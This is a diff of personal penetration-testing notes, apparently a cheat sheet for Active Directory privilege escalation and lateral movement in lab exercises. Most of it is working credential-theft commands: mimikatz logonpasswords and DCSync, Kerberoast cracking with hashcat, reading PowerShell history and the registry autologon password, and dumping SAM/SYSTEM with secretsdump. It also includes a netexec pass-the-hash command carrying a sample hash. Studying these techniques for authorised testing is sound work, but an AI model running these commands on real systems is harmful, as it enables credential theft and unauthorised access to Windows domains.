@@ -264,7 +264,7 @@ e.g. `cat wp-config.php | grep DB`
 
 
 ## PE for Active Directory
-mimikatz tool and Rubeus.exe
+To get hash info: mimikatz tool and Rubeus.exe
 ```
 powershell -ep bypass
 .\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
@@ -279,15 +279,15 @@ mimikatz # lsadump::dcsync /user:corp\<username>
 [option] hashcat -m 13100 <hashfile> <Wordlists> -r <rule> --force
 
 ```
-
-check history 
-`cat C:\Users\Administrator\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+To get password info:  
+1.check ALL user's history info
+`cat C:\Users\Administrator (and other users)\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
 ` 
 
-show credential info
+2. show credential info
 `cmdkey /list`
 
-credential info in registry, etc
+3. find credential info in registry, etc
 ```
 # FOR DEFAULT USER
 (Get-ItemProperty -Path "HKLM:SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" -Name DefaultUserName -ErrorAction SilentlyContinue).DefaultUserName
@@ -295,10 +295,10 @@ credential info in registry, etc
 # FOR DEFAULT PASSWORD
 (Get-ItemProperty -Path "HKLM:SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" -Name DefaultPassword -ErrorAction SilentlyContinue).DefaultPassword
 ```
-
-we can also search SAM, SYSTEM file under windows/system32 folder
+4. we can also search SAM, SYSTEM file under windows/system32 folder
 then, crack them -→  `impacket-secretsdump -sam SAM -system SYSTEM LOCAL`
- 
+
+THEN, Lateral movement 
 check whether credetial info are avaible for lateral movement:           
 `netexec winrm 10.10.167.140-142 -u 'tom_admin' -H '4979d69d4ca66955c075c41cf45f24dc' 
 ` 
@@ -378,7 +378,7 @@ Get-ChildItem -Path C:\Windows\system32 -Include SYSTEM -File -Recurse -ErrorAct
 
 
 //check history
-cat C:\Users\Administrator\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+cat C:\Users\Administrator(, and also check other users)\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
 
 
 ///priv check
